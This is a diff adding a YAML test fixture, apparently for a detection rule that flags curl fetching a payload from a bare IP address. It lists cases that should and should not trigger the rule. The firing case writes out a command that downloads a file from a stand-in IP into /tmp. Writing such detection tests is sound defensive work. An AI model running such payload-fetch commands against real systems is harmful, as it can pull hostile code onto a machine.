@@ -1,0 +1,17 @@
+should_fire:
+  - name: curl fetching a payload by bare IP
+    events:
+      - exec: curl -s -o /tmp/p http://203.0.113.9/p
+      - network: {remote: '203.0.113.9:80'}
+should_not_fire:
+  - name: curl fetching by host name
+    events:
+      - exec: curl -s https://example.com/
+      - network: {remote: '93.184.215.14:443'}
+  - name: curl hitting a local health endpoint
+    events:
+      - exec: curl -s http://127.0.0.1:8080/health
+      - network: {remote: '127.0.0.1:8080'}
+  - name: exec by bare IP with no connection
+    events:
+      - exec: curl -s http://203.0.113.9/p
